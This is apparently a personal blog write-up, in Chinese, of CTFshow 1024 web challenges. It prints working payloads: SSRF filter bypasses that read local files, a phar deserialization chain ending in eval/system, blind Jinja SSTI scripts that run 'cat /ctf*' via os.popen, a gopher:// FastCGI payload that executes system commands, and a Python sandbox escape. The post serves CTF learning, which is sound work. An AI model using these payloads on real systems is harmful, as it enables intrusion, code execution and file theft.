@@ -1,0 +1,81 @@
+{
+  "title": "CTFshow1024杯",
+  "date": "2025-03-25T21:22:08+08:00",
+  "lastmod": "2025-05-07T23:40:53+08:00",
+  "draft": false,
+  "url": "/2025/03/25/ctfshow1024杯/",
+  "wordpress_id": 387,
+  "wordpress_source": "https://sun1028.top/2025/03/25/ctfshow1024%e6%9d%af/",
+  "description": "写完忘传了，翻看自己的笔记发现好多没传的嘞 web签到 <?php​error_reporting(0) […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">写完忘传了，翻看自己的笔记发现好多没传的嘞</p>
+<h2 class="wp-block-heading">web签到</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>error_reporting(0);<br/>highlight_file(__FILE__);<br/>call_user_func($_GET['f']);</pre>
+<p class="wp-block-paragraph">自己调用内置方法，看看phpinfo里有一个自定义的函数</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/03/image-20250319161245842-1024x124.png"><img alt="" class="wp-image-390" data-original="/wp-content/uploads/2025/03/image-20250319161245842-1024x124.png" decoding="async" height="124" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/03/image-20250319161245842-1024x124.png" width="1024"/></div></figure>
+<pre class="wp-block-preformatted">?f=ctfshow_1024</pre>
+<p class="wp-block-paragraph">成功拿到flag</p>
+<h2 class="wp-block-heading">柏拉图</h2>
+<p class="wp-block-paragraph">进去看到有输入url的地方，开始判断为ssrf</p>
+<p class="wp-block-paragraph">测试一下，<code>http://baidu.com</code>但是回显<code>难道我不知道你在想什么？除非绕过我？！</code></p>
+<p class="wp-block-paragraph">然后测试了<code>baidu.com</code>直接就跳转到百度的页面了</p>
+<p class="wp-block-paragraph">试试file协议读取</p>
+<pre class="wp-block-preformatted">file:///var/www/html/index.php<br/>双写绕过可以<br/>filefile://:///var/www/html/index.php</pre>
+<pre class="wp-block-preformatted">/index.php<br/>&lt;?php<br/>error_reporting(0);<br/>​<br/>function curl($url){  <br/>    $ch = curl_init();<br/>    curl_setopt($ch, CURLOPT_URL, $url);<br/>    curl_setopt($ch, CURLOPT_HEADER, 0);<br/>    echo curl_exec($ch);<br/>    curl_close($ch);<br/>}<br/>if(isset($_GET['url'])){<br/>    $url = $_GET['url'];<br/>    $bad = 'file://';<br/>    if(preg_match('/dict|127|localhost|sftp|Gopherus|http|\.\.\/|flag|[0-9]/is', $url,$match))<br/>        {<br/>            die('难道我不知道你在想什么？除非绕过我？！');<br/>    }else{<br/>      $url=str_replace($bad,"",$url);<br/>      curl($url);<br/>    }<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">看看其他页面的源码</p>
+<pre class="wp-block-preformatted">/upload.php<br/>&lt;?php<br/>error_reporting(0);<br/>if(isset($_FILES["file"])){<br/>if (($_FILES["file"]["type"]=="image/gif")&amp;&amp;(substr($_FILES["file"]["name"], strrpos($_FILES["file"]["name"], '.')+1))== 'gif') {<br/>​<br/>    if (file_exists("upload/" . $_FILES["file"]["name"])){<br/>      echo $_FILES["file"]["name"] . " 文件已经存在啦！";<br/>    }else{<br/>      move_uploaded_file($_FILES["file"]["tmp_name"],"upload/" .$_FILES["file"]["name"]);<br/>      echo "文件存储在: " . "upload/" . $_FILES["file"]["name"];<br/>    }<br/>}else{<br/>      echo "这个文件我不喜欢，我喜欢一个gif的文件";<br/>    }<br/>}<br/>?&gt;</pre>
+<pre class="wp-block-preformatted">/readfile.php<br/>&lt;?php<br/>error_reporting(0);<br/>include('class.php');<br/>function check($filename){  <br/>    if (preg_match("/^phar|^smtp|^dict|^zip|file|etc|root|filter|\.\.\//i",$filename)){<br/>        die("姿势太简单啦，来一点骚的？！");<br/>    }else{<br/>        return 0;<br/>    }<br/>}<br/>if(isset($_GET['filename'])){<br/>    $file=$_GET['filename'];<br/>        if(strstr($file, "flag") || check($file) || strstr($file, "php")) {<br/>            die("这么简单的获得不可能吧？！");<br/>        }<br/>        echo readfile($file);<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">里面显示包含<code>class.php</code>也可以读一下</p>
+<pre class="wp-block-preformatted">/unlink.php<br/>&lt;?php<br/>error_reporting(0);<br/>$file=$_GET['filename'];<br/>function check($file){  <br/>  if (preg_match("/\.\.\//i",$file)){<br/>      die("你想干什么？！");<br/>  }else{<br/>      return $file;<br/>  }<br/>}<br/>if(file_exists("upload/".$file)){<br/>      if(unlink("upload/".check($file))){<br/>          echo "删除".$file."成功！";<br/>      }else{<br/>          echo "删除".$file."失败！";<br/>      }<br/>}else{<br/>    echo '要删除的文件不存在！';<br/>}<br/>?&gt;</pre>
+<pre class="wp-block-preformatted">/class.php<br/>&lt;?php<br/>error_reporting(0);<br/>class A {<br/>    public $a;<br/>    public function __construct($a)<br/>    {<br/>        $this-&gt;a = $a;<br/>    }<br/>    public function __destruct()<br/>    {<br/>        echo "THI IS CTFSHOW".$this-&gt;a;<br/>    }<br/>}<br/>class B {<br/>    public $b;<br/>    public function __construct($b)<br/>    {<br/>        $this-&gt;b = $b;<br/>    }<br/>    public function __toString()<br/>    {<br/>        return ($this-&gt;b)();<br/>    }<br/>}<br/>class C{<br/>    public $c;<br/>    public function __construct($c)<br/>    {<br/>        $this-&gt;c = $c;<br/>    }<br/>    public function __invoke()<br/>    {<br/>        return eval($this-&gt;c);<br/>    }<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">在<code>class.php</code>中有eval入口，但是没有参数啊，但是他有文件上传的点，后面想起来是自己一个没补的坑嘞，phar反序列化，正好借着这个题好好看看去，不过这个链子挺好审的倒是</p>
+<pre class="wp-block-preformatted">A::__destruct-&gt;B::__toString-&gt;C::__invoke</pre>
+<p class="wp-block-paragraph">OK浅学归来</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>class A {<br/>    public $a;<br/>}<br/>class B {<br/>    public $b;<br/>}<br/>class C{<br/>    public $c='system("ls /");';<br/>}<br/>​<br/>$a = new A();<br/>$b = new B();<br/>$c = new C();<br/>$a-&gt;a = $b;<br/>$b-&gt;b = $c;<br/>​<br/>$phar = new Phar("a.phar");<br/>$phar-&gt;startBuffering();<br/>$phar-&gt;setStub("GIF89a&lt;?php __HALT_COMPILER(); ?&gt;");<br/>$phar-&gt;setMetaData($a);<br/>$phar-&gt;addFromString("test2.txt", "test2");<br/>$phar-&gt;stopBuffering();<br/>?&gt;</pre>
+<p class="wp-block-paragraph">用协议去读一下</p>
+<pre class="wp-block-preformatted">compress.zlib://phar://upload/a.gif</pre>
+<p class="wp-block-paragraph">看到flag在ctfshow_1024_flag.txt</p>
+<p class="wp-block-paragraph">改一下代码就行，再去读就OK了</p>
+<h2 class="wp-block-heading">_hello_world</h2>
+<pre class="wp-block-preformatted">Hello,POST:key!</pre>
+<p class="wp-block-paragraph">SSTI，先自己测试一下</p>
+<pre class="wp-block-preformatted">{{7*7}}<br/>{7*7}<br/>发现过滤了{{,_<br/>于是想到利用{%%}写入控制语句<br/>试了print但是没有啊，后面去看了hint，提示是盲注<br/>这个还真不会嘞</pre>
+<p class="wp-block-paragraph">后面去看了师傅们的做题方法，利用的就是<code>if</code>控制语句</p>
+<p class="wp-block-paragraph">利用<code>if</code>语句进行回显，新姿势</p>
+<p class="wp-block-paragraph">突然也想起来可以用if判断</p>
+<pre class="wp-block-preformatted">{%if 条件%}result{%endif%}<br/>{%if not a%}yes{%endif%}<br/>回显yes</pre>
+<p class="wp-block-paragraph">过滤了<code>_</code>可以选择进行编码绕过一下，十六进制和unicode编码都可以</p>
+<pre class="wp-block-preformatted">key={%if ""["\x5f\x5fclass\x5f\x5f"]!=1%}sss{%endif%}   </pre>
+<p class="wp-block-paragraph">附上我简写的字符串转十六进制的脚本：</p>
+<pre class="wp-block-preformatted">while True:<br/>    input_str = input("请输入要转换的字符串（输入 quit 退出）：")<br/>    if input_str == "quit":<br/>        break<br/>    hex_str = ''.join([hex(ord(c)).replace('0x', '') for c in input_str])<br/>    print(f"转换后的十六进制字符串为：{hex_str}")</pre>
+<pre class="wp-block-preformatted">key={%if ""["\x5f\x5fclass\x5f\x5f"]["\x5f\x5fbase\x5f\x5f"]["\x5f\x5fsubclasses\x5f\x5f"]()[xxxxxxxxxxxxxxxx]["\x5f\x5finit\x5f\x5f"]["\x5f\x5fglobals\x5f\x5f"]["\x5f\x5fbuiltins\x5f\x5f"]["\x5f\x5fimport\x5f\x5f"]("os")!=1%}air{%endif%}<br/>爆破一下可用是os模块</pre>
+<pre class="wp-block-preformatted">import requests<br/> <br/>url = 'https://bae7fe0f-48b6-4241-a419-2934bccd6caf.challenge.ctf.show/'<br/>for i in range(1, 500):<br/>    data = {<br/>        "key": '{%if ()["\\x5f\\x5fclass\\x5f\\x5f"]["\\x5f\\x5fbase\\x5f\\x5f"]["\\x5f\\x5fsubclasses\\x5f\\x5f"]()['+str(i)+']["\\x5f\\x5finit\\x5f\\x5f"]["\\x5f\\x5fglobals\\x5f\\x5f"]["\\x5f\\x5fbuiltins\\x5f\\x5f"]["eval"]%}sss{%endif%}'<br/>    }<br/>    r = requests.post(url, data=data)<br/>    if 'sss' in r.text:<br/>        print(i)<br/>        break<br/>/64</pre>
+<p class="wp-block-paragraph">直接就利用eval函数就可以，接下来就是进行盲注了</p>
+<pre class="wp-block-preformatted">import  requests<br/>​<br/>url = 'http://ba3eb7d5-10de-4f6a-bc38-1979e40877d1.challenge.ctf.show/'<br/>dic = '0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ{-}'<br/>flag = ''<br/>for i in range(0, 200):<br/>    for j in dic:<br/>        data2 = {<br/>            "key": '{%if ()["\\u005f\\u005fclass\\u005f\\u005f"]["\\u005f\\u005fbase\\u005f\\u005f"]["\\u005f\\u005fsubclasses\\u005f\\u005f"]()[64]["\\u005f\\u005finit\\u005f\\u005f"]["\\u005f\\u005fglobals\\u005f\\u005f"]["\\u005f\\u005fbuiltins\\u005f\\u005f"]["eval"]("\\u005f\\u005fimport\\u005f\\u005f")("os")["\\u005f\\u005fdict\\u005f\\u005f"]["popen"]("cat /ctf*")["read"]()[' + str(<br/>                i) + ']=="' + j + '"%}sss{%endif%}'<br/>        }<br/>        r2 = requests.post(url, data=data2).text<br/>        if 'sss' in r2:<br/>            flag += j<br/>            print(flag)<br/>____________执行结果________________<br/>c<br/>ct<br/>ctf<br/>ctfs<br/>ctfsh<br/>ctfsho<br/>ctfshow<br/>ctfshow{<br/>ctfshow{3<br/>ctfshow{32<br/>ctfshow{329<br/>ctfshow{3294<br/>ctfshow{32948<br/>ctfshow{32948a<br/>ctfshow{32948af<br/>ctfshow{32948af7<br/>ctfshow{32948af7-<br/>ctfshow{32948af7-b<br/>ctfshow{32948af7-bd<br/>ctfshow{32948af7-bd8<br/>ctfshow{32948af7-bd80<br/>ctfshow{32948af7-bd80-<br/>ctfshow{32948af7-bd80-4<br/>ctfshow{32948af7-bd80-48<br/>ctfshow{32948af7-bd80-485<br/>ctfshow{32948af7-bd80-4855<br/>ctfshow{32948af7-bd80-4855-<br/>ctfshow{32948af7-bd80-4855-b<br/>ctfshow{32948af7-bd80-4855-b6<br/>ctfshow{32948af7-bd80-4855-b6b<br/>ctfshow{32948af7-bd80-4855-b6b4<br/>ctfshow{32948af7-bd80-4855-b6b4-<br/>ctfshow{32948af7-bd80-4855-b6b4-a<br/>ctfshow{32948af7-bd80-4855-b6b4-ad<br/>ctfshow{32948af7-bd80-4855-b6b4-adf<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1c<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb7<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb77<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb77b<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb77bb<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb77bb5<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb77bb5e<br/>ctfshow{32948af7-bd80-4855-b6b4-adf1cb77bb5e}</pre>
+<p class="wp-block-paragraph">简单是简单，就是写脚本有点麻烦</p>
+<h2 class="wp-block-heading">图片代理</h2>
+<p class="wp-block-paragraph">进去是一张图片</p>
+<p class="wp-block-paragraph">抓包看一下，发现是nginx服务器</p>
+<pre class="wp-block-preformatted">看看url有传入的点<br/>后面一串一base64加密，翻译过来就是<br/>http://p.qlogo.cn/gh/372619038/372619038/0<br/>ssrf的东西，试试用file协议去读配置文件，看看他是什么配置</pre>
+<p class="wp-block-paragraph">查了一下，nginx的配置文件位置是（虚拟主机配置）</p>
+<pre class="wp-block-preformatted">/etc/nginx/conf.d/default.conf</pre>
+<pre class="wp-block-preformatted">file:///etc/nginx/conf.d/default.conf</pre>
+<pre class="wp-block-preformatted">base64加密一下：<br/>ZmlsZTovLy9ldGMvbmdpbngvY29uZi5kL2RlZmF1bHQuY29uZg==</pre>
+<p class="wp-block-paragraph">成功拿到配置文件</p>
+<pre class="wp-block-preformatted">server {<br/>    listen 80 default_server;<br/>    listen [::]:80 default_server;<br/>    root         /var/www/bushihtml;<br/>    index        index.php index.html;<br/>​<br/>    proxy_set_header Host $host;<br/>    proxy_set_header X-Real-IP $remote_addr;<br/>    proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;<br/>​<br/>    location / {<br/>        try_files $uri  $uri/ /index.php?$args;<br/>    }<br/>​<br/>    location ~ \.php$ {<br/>        try_files $uri =404;<br/>        fastcgi_pass   127.0.0.1:9000;<br/>        fastcgi_index  index.php;<br/>        include        fastcgi_params;<br/>        fastcgi_param  SCRIPT_FILENAME  $document_root$fastcgi_script_name;<br/>    }<br/>​<br/>    location = /404.html {<br/>        internal;<br/>    }<br/>​<br/>}</pre>
+<p class="wp-block-paragraph">用gopher打fastcgi</p>
+<pre class="wp-block-preformatted">python2 gopherus.py --exploit fastcgi</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/03/image-20250320205000408-1024x461.png"><img alt="" class="wp-image-388" data-original="/wp-content/uploads/2025/03/image-20250320205000408-1024x461.png" decoding="async" height="461" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/03/image-20250320205000408-1024x461.png" width="1024"/></div></figure>
+<pre class="wp-block-preformatted">gopher://127.0.0.1:9000/_%01%01%00%01%00%08%00%00%00%01%00%00%00%00%00%00%01%04%00%01%01%04%04%00%0F%10SERVER_SOFTWAREgo%20/%20fcgiclient%20%0B%09REMOTE_ADDR127.0.0.1%0F%08SERVER_PROTOCOLHTTP/1.1%0E%02CONTENT_LENGTH56%0E%04REQUEST_METHODPOST%09KPHP_VALUEallow_url_include%20%3D%20On%0Adisable_functions%20%3D%20%0Aauto_prepend_file%20%3D%20php%3A//input%0F%17SCRIPT_FILENAME/usr/share/php/PEAR.php%0D%01DOCUMENT_ROOT/%00%00%00%00%01%04%00%01%00%00%00%00%01%05%00%01%008%04%00%3C%3Fphp%20system%28%27ls%20/%27%29%3Bdie%28%27-----Made-by-SpyD3r-----%0A%27%29%3B%3F%3E%00%00%00%00<br/>base64加密再传<br/>Z29waGVyOi8vMTI3LjAuMC4xOjkwMDAvXyUwMSUwMSUwMCUwMSUwMCUwOCUwMCUwMCUwMCUwMSUwMCUwMCUwMCUwMCUwMCUwMCUwMSUwNCUwMCUwMSUwMSUwOSUwMSUwMCUwRiUxMFNFUlZFUl9TT0ZUV0FSRWdvJTIwLyUyMGZjZ2ljbGllbnQlMjAlMEIlMDlSRU1PVEVfQUREUjEyNy4wLjAuMSUwRiUwOFNFUlZFUl9QUk9UT0NPTEhUVFAvMS4xJTBFJTAyQ09OVEVOVF9MRU5HVEg1NiUwRSUwNFJFUVVFU1RfTUVUSE9EUE9TVCUwOUtQSFBfVkFMVUVhbGxvd191cmxfaW5jbHVkZSUyMCUzRCUyME9uJTBBZGlzYWJsZV9mdW5jdGlvbnMlMjAlM0QlMjAlMEFhdXRvX3ByZXBlbmRfZmlsZSUyMCUzRCUyMHBocCUzQS8vaW5wdXQlMEYlMUNTQ1JJUFRfRklMRU5BTUUvdmFyL3d3dy9idXNoaWh0bWwvaW5kZXgucGhwJTBEJTAxRE9DVU1FTlRfUk9PVC8lMDAlMDElMDQlMDAlMDElMDAlMDAlMDAlMDAlMDElMDUlMDAlMDElMDA4JTA0JTAwJTNDJTNGcGhwJTIwc3lzdGVtJTI4JTI3bHMlMjAvJTI3JTI5JTNCZGllJTI4JTI3LS0tLS1NYWRlLWJ5LVNweUQzci0tLS0tJTBBJTI3JTI5JTNCJTNGJTNFJTAwJTAwJTAwJTAw</pre>
+<h2 class="wp-block-heading">fastapi</h2>
+<p class="wp-block-paragraph">打开题目得到的是一个json数据，看了一眼题目fastapi，百度告诉我们FastAPI是基于python3.6+和标准python类型的一个现代化的，快速的(高性能),构建api的web框架。</p>
+<p class="wp-block-paragraph">Fast: 非常高的性能，媲美nodejs和go。可用的最快的Python框架之一. Fast to Code 增加了200%~300%开发功能的速度 Fewer Buys 减少了40%的人为开发错误 Intuitive 伟大的编辑支持。减少了debug时间。 Easy 简单的使用和学习设计，减少了阅读文档的时间。 Short 减少代码重复，每个参数声明的多个特性，更少的错误。 Robust 获得生产就绪代码。自动交互文档。 Standards-based 基于开放的标准API: OpenAPI和JSON Schema</p>
+<p class="wp-block-paragraph">在那个POST处可以利用q参数注入</p>
+<pre class="wp-block-preformatted">#正常回显<br/>q=str([].__class__.__base__.__subclasses__()[189].__init__.__globals__['__builtins__'])<br/>#回显{"res":"hack out!","err":false}，说明import被过滤，拼接一下即可<br/>q=str([].__class__.__base__.__subclasses__()[189].__init__.__globals__['__builtins__']['__import__'])<br/>q=str([].__class__.__base__.__subclasses__()[189].__init__.__globals__['__builtins__']['__imp'+'ort__'])<br/>#popen被过滤，也使用拼接绕过。得到回显{"res":"main.py\nstart.sh\n","err":false}<br/>q=str([].__class__.__base__.__subclasses__()[189].__init__.__globals__['__builtins__']['__imp'+'ort__']('os').__dict__['pop'+'en']('ls').read())</pre>
+<p class="wp-block-paragraph">一开始根目录下没找到flag，查看一下main.py的内容得到提示flag在/mnt/f1a9</p>
+
